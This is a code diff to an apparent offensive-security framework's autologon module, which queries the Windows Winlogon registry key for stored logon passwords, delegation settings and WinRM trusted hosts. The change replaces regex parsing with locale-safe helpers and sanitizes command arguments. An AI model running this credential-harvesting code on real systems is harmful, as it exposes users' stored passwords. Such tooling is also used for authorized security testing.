@@ -35,6 +35,7 @@ MITRE ATT&CK: T1552.002 (Unsecured Credentials: Credentials in Registry)
 
 from __future__ import annotations
 
+import logging
 import re
 from datetime import UTC, datetime
 from typing import Any
@@ -51,6 +52,9 @@ from winxploit.core.module_result import (
     CredentialInfo,
     ModuleResult,
 )
+from winxploit.utils.locale import get_reg_dword, get_reg_value, parse_reg_query, sanitize_command_arg
+
+logger = logging.getLogger(__name__)
 
 # ---------------------------------------------------------------------------
 # Registry locations for autologon credentials
@@ -190,10 +194,8 @@ class AutologonModule(BaseModule):
             )
 
             if rc == 0 and stdout:
-                match = re.search(
-                    r"AutoAdminLogon\s+REG_SZ\s+(\S+)", stdout,
-                )
-                if match and match.group(1) == "1":
+                auto_logon_val = get_reg_value(stdout, "AutoAdminLogon")
+                if auto_logon_val and auto_logon_val.strip() == "1":
                     # Check if DefaultPassword exists
                     stdout_pw, _, _ = await self._exec(
                         session,
@@ -427,24 +429,28 @@ class AutologonModule(BaseModule):
     ) -> dict[str, str]:
         """Read all relevant values from the Winlogon registry key.
 
+        Uses ``get_reg_value`` from ``winxploit.utils.locale`` for
+        locale-safe registry output parsing.
+
         Returns:
             Dictionary mapping value names to their data.
         """
         data: dict[str, str] = {}
 
         for value_name in _WINLOGON_VALUES:
+            try:
+                safe_name = sanitize_command_arg(value_name)
+            except ValueError:
+                logger.warning("Skipping unsafe registry value name: %r", value_name)
+                continue
             stdout, _, rc = await self._exec(
                 session,
-                f'reg query "{_WINLOGON_KEY}" /v {value_name} 2>nul',
+                f'reg query "{_WINLOGON_KEY}" /v {safe_name} 2>nul',
             )
             if rc == 0 and stdout:
-                # Parse reg query output: ValueName REG_TYPE Data
-                match = re.search(
-                    rf"{re.escape(value_name)}\s+REG_\w+\s+(.*)",
-                    stdout,
-                )
-                if match:
-                    data[value_name] = match.group(1).strip()
+                val = get_reg_value(stdout, value_name)
+                if val is not None:
+                    data[value_name] = val
 
         return data
 
@@ -495,11 +501,9 @@ class AutologonModule(BaseModule):
                 current_hint = ""
 
             elif "UsernameHint" in line:
-                match = re.search(
-                    r"UsernameHint\s+REG_SZ\s+(.+)", line,
-                )
-                if match:
-                    current_hint = match.group(1).strip()
+                hint_val = get_reg_value(line, "UsernameHint")
+                if hint_val is not None:
+                    current_hint = hint_val
 
         # Don't forget the last entry
         if current_server:
@@ -550,28 +554,23 @@ class AutologonModule(BaseModule):
             )
             return delegation
 
-        # Parse delegation settings
+        # Parse delegation settings using locale-safe helpers
         allow_default = False
         allow_ntlm = False
         targets: list[str] = []
 
-        for line in stdout.splitlines():
-            line = line.strip()
+        allow_default_val = get_reg_dword(stdout, "AllowDefaultCredentials")
+        if allow_default_val is not None:
+            allow_default = allow_default_val == 1
 
-            if "AllowDefaultCredentials" in line and "REG_DWORD" in line:
-                match = re.search(r"REG_DWORD\s+0x(\S+)", line)
-                if match:
-                    allow_default = int(match.group(1), 16) == 1
+        allow_ntlm_val = get_reg_dword(stdout, "AllowDefCredentialsWhenNTLMOnly")
+        if allow_ntlm_val is not None:
+            allow_ntlm = allow_ntlm_val == 1
 
-            if "AllowDefCredentialsWhenNTLMOnly" in line:
-                match = re.search(r"REG_DWORD\s+0x(\S+)", line)
-                if match:
-                    allow_ntlm = int(match.group(1), 16) == 1
-
-            # Server targets (numbered values like "1", "2", etc.)
-            match = re.search(r'^\d+\s+REG_SZ\s+(.+)', line)
-            if match:
-                targets.append(match.group(1).strip())
+        # Server targets (numbered values like "1", "2", etc.)
+        for rv in parse_reg_query(stdout):
+            if rv.name.isdigit() and rv.type == "REG_SZ" and rv.data:
+                targets.append(rv.data)
 
         delegation["allow_default_credentials"] = allow_default
         delegation["allow_ntlm_only"] = allow_ntlm
@@ -615,11 +614,9 @@ class AutologonModule(BaseModule):
             session, f'reg query "{winrm_key}" /v TrustedHosts 2>nul',
         )
         if rc == 0 and stdout:
-            match = re.search(
-                r"TrustedHosts\s+REG_SZ\s+(.+)", stdout,
-            )
-            if match:
-                trusted = match.group(1).strip()
+            trusted_val = get_reg_value(stdout, "TrustedHosts")
+            if trusted_val is not None:
+                trusted = trusted_val.strip()
                 winrm_data["trusted_hosts"] = trusted
                 if trusted and trusted != "(value not set)":
                     output_lines.append(
